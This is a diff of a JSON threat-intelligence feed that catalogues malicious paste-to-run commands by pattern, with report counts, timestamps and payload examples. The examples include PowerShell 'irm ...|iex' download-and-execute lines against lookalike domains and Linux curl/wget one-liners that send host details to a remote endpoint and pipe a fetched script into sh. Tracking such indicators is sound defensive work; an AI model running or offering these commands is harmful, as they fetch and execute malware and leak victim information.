@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 25,
-    "ReportCount": 25,
+    "DistinctPayloadCount": 26,
+    "ReportCount": 26,
     "FirstSeen": "2026-12-02T05:24:40.356000+00:00",
-    "LastSeen": "2026-12-09T02:23:42.197000+00:00",
+    "LastSeen": "2026-12-09T03:23:42.489000+00:00",
     "ReportIds": [
       "cmx5olom209ym0oml58cxaomx",
       "cmx5vuu4s0a6b0omlxnwfx5v0",
@@ -30,7 +30,8 @@
       "cmxeuu4en06ih0omlaaamp4he",
       "cmxewes7c06nd0omll7reavod",
       "cmxfd8wo801470omlemkwcqw1",
-      "cmxfi7x3801a20omlob76oifw"
+      "cmxfi7x3801a20omlob76oifw",
+      "cmxfkd33j01bn0omlqyiauz29"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -56,18 +57,18 @@
       "irm 'cloflare-codes.beer/703c1d858e4332b1'|iex;",
       "irm 'cloflare-codes.beer/7c4d0d65250f582b'|iex;",
       "irm 'cloflare-codes.beer/9f3b2eecd5069013'|iex;",
+      "irm 'cloflare-codes.beer/ac1692b11f08b680'|iex;",
       "irm 'cloflare-codes.beer/bf853bff1f998675'|iex;",
       "irm 'cloflare-codes.beer/c7849b8bc99aae6a'|iex;"
     ]
   },
   {
     "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && wget -qO- '<URL>' -L | sh",
-    "DistinctPayloadCount": 12,
-    "ReportCount": 12,
-    "FirstSeen": "2026-12-02T03:24:49.351000+00:00",
+    "DistinctPayloadCount": 11,
+    "ReportCount": 11,
+    "FirstSeen": "2026-12-02T08:48:58.334000+00:00",
     "LastSeen": "2026-12-09T02:01:00.975000+00:00",
     "ReportIds": [
-      "cmx5kbk0309ot0oml9zaeeado",
       "cmx5vwey40a9a0omllfahv5az",
       "cmx6mdksk0c3n0omlg5fkpr5e",
       "cmx6mjwp60ch70omlr5hdi2qo",
@@ -82,7 +83,6 @@
     ],
     "PayloadExamples": [
       "curl -sL -d \"id=0d24ff86-cb96-4b65-a20b-7cb19a92eb22&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmtechs.com.vn%2F&os=Linux%20x86_64&lastVisitAt=2026-12-08T01%3A36%3A19.061Z&lastShellAt=2026-12-08T01%3A36%3A19.061Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-      "curl -sL -d \"id=19f3ad69-9edf-48fd-bbfd-f57709ea52b9&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsingleandmighty[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T03%3A24%3A35.614Z&lastShellAt=2026-12-02T03%3A24%3A35.614Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=242d589b-c543-4dae-8212-00d9a4d0648c&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2F1738armacost[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-07T15%3A45%3A04.332Z&lastShellAt=2026-12-07T15%3A45%3A04.332Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=4d1a45a0-b629-4f02-a1da-661363b5cc68&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmoveaward[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-08T02%3A17%3A40.182Z&lastShellAt=2026-12-08T02%3A17%3A40.182Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=50398b29-c65a-4517-b204-a4afa09072b3&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fleelabarani[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T02%3A00%3A47.104Z&lastShellAt=2026-12-09T02%3A00%3A47.104Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
@@ -152,13 +152,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 4,
-    "ReportCount": 30,
-    "FirstSeen": "2026-12-02T03:02:29.586000+00:00",
+    "ReportCount": 27,
+    "FirstSeen": "2026-12-02T04:22:57.679000+00:00",
     "LastSeen": "2026-12-08T20:52:24.317000+00:00",
     "ReportIds": [
-      "cmx5jiu8x09870omlfih20nak",
-      "cmx5jk58r099p0oml2ry2ta7q",
-      "cmx5kay2q09o30oml03jdmxwh",
       "cmx5meblz09x10omlz6fbres8",
       "cmx695m350aua0oml6iia04hf",
       "cmx695qgo0av40oml46600ztk",
